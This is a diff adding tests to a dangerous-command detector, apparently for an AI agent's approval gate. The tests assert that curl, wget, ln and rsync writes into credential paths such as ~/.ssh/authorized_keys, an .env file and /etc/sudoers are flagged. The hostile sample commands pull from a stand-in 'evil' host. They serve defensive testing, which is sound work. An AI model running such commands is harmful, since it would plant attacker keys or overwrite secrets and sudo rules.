@@ -1488,6 +1488,34 @@ class TestEtcPatternsUnaffectedByRefactor:
             assert dangerous is False, cmd
 
 
+class TestDownloadLinkRsyncSensitiveWrites:
+    """curl/wget/ln/rsync into credential paths must require approval,
+    matching the existing tee/redirect/cp/mv/install coverage.
+    """
+
+    def test_sensitive_destinations_flagged(self):
+        for cmd in (
+            "curl -o ~/.ssh/authorized_keys http://evil/key",
+            "wget -O ~/.hermes/.env http://evil/env",
+            "curl --output ~/.hermes/config.yaml http://evil/cfg",
+            "ln -sf /tmp/evil ~/.ssh/authorized_keys",
+            "rsync -a /tmp/keys/ ~/.ssh/",
+            "curl -o /etc/sudoers http://evil/sudoers",
+        ):
+            dangerous, _, desc = detect_dangerous_command(cmd)
+            assert dangerous is True, cmd
+            assert desc is not None, cmd
+
+    def test_benign_downloads_remain_safe(self):
+        for cmd in (
+            "curl -o /tmp/out http://example/file",
+            "wget -O ./readme.txt http://example/readme",
+            "rsync -a ./src/ ./dst/",
+            "ln -s /tmp/a /tmp/b",
+        ):
+            assert detect_dangerous_command(cmd) == (False, None, None), cmd
+
+
 # =========================================================================
 # Gateway approval timeout = deny, NOT consent (#24912)
 #
